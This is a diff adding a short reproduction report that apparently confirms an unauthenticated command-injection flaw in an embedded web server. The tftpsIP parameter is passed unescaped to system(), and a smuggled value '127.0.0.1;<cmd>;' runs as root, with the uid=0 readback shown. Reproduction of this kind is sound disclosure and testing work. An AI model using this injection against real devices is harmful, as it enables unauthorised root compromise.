@@ -1,0 +1,8 @@
+  kind     check                                          observed                 expected       verdict
+  -------------------------------------------------------------------------------------------------------
+  control  GET / (webs alive)                             yes                      yes            OK     
+  control  POST benign tftpsIP=127.0.0.1                  HTTP 200                 HTTP 200       OK     
+  exploit  POST tftpsIP='127.0.0.1;<cmd>;'                HTTP 200 in 23.5s        HTTP 200, ran  OK     
+  control  same endpoint, no Authorization header at all  HTTP 200                 HTTP 200       OK     
+  exploit  readback contains 'uid=0'                      uid=0(root) gid=0(root)  uid=0          OK     
+REPRO_VERDICT: PASS tftpsIP reaches system() unescaped and ran the injected command
